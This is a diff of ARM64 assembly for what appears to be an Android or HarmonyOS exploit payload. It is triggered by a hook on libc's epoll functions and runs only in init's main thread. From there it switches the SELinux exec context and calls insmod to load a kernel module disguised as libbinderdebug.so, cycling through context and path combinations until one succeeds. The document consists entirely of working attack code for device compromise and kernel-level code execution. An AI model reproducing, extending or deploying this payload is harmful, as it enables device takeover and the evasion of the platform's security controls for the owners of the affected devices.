@@ -13,13 +13,22 @@ libcxx_data:
 
 mutex_file:
     .asciz "/dev/df"
-selinux_ctx:
-    .asciz "u:r:vendor_modprobe:s0"
-selinux_ctx_end:
+exec_fail_file:
+    .asciz "/dev/dfie0"
 attr_exec:
     .asciz "/proc/self/attr/exec"
-exe_path:
+ctx_vm:
+    .asciz "u:r:vendor_modprobe:s0"
+ctx_vm_end:
+ctx_init:
+    .asciz "u:r:init:s0"
+ctx_init_end:
+insmod_v:
     .asciz "/vendor/bin/insmod"
+insmod_v_end:
+insmod_s:
+    .asciz "/system/bin/insmod"
+insmod_s_end:
 ko_target:
     .ascii "/vendor/lib64/libbinderdebug.so\0"
     .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
@@ -46,7 +55,10 @@ libcxx_start:
     cbnz    w0, return
 
     // Detect init tid = 1
-    // We need thread 1 to use the default namespace
+    // We need thread 1 to use the default namespace. On HOS init never logs
+    // through iostream, which is why the trigger hook lives on the epoll
+    // family in libc.so - but the payload still belongs to init's main
+    // thread only, whoever summoned it.
     mov     x8, SYS_gettid
     svc     0
     cmp     w0, 1
@@ -99,28 +111,23 @@ libcxx_start:
     svc     0
     cbnz    w0, myexit
 
-    // ── grandchild: insmod the KO as vendor_modprobe ──────────────────────
-    // open /proc/self/attr/exec
-    mov     x0, -100
-    adr     x1, attr_exec
-    movl    x2, (O_WRONLY|O_CLOEXEC)
-    mov     x8, #SYS_openat
-    svc     0
-    adr     x1, selinux_ctx
-    mov     x2, selinux_ctx_end - selinux_ctx
-    mov     x8, #SYS_write
-    svc     0
+    // ── grandchild: insmod the KO ─────────────────────────────────────────
+    // Upstream assumed /vendor/bin/insmod under u:r:vendor_modprobe:s0. HOS
+    // may ship the toybox insmod applet at /system/bin/insmod instead, or
+    // allow module loading from init itself, so every (context, path) combo
+    // is tried in turn; each execve returning means that combo failed.
+    try_exec ctx_vm, ctx_vm_end, insmod_v
+    try_exec ctx_init, ctx_init_end, insmod_v
+    try_exec ctx_init, ctx_init_end, insmod_s
+    try_exec ctx_vm, ctx_vm_end, insmod_s
 
-    // execve("/vendor/bin/insmod", [exe_path, ko_target, NULL], NULL)
-    adr     x1, exe_path
-    str     x1, [sp]
-    adr     x1, ko_target
-    str     x1, [sp, 8]
-    str     xzr, [sp, 16]
-    adr     x0, exe_path
-    mov     x1, sp
-    mov     x2, xzr
-    mov     x8, #SYS_execve
+    // Every execve failed. Leave a marker so the run log can tell "no insmod
+    // binary / no transition allowed" apart from "kernel rejected the module".
+    mov     x0, -100
+    adr     x1, exec_fail_file
+    movl    x2, (O_CREAT|O_EXCL|O_CLOEXEC)
+    mov     x3, xzr
+    mov     x8, #SYS_openat
     svc     0
 
 myexit:
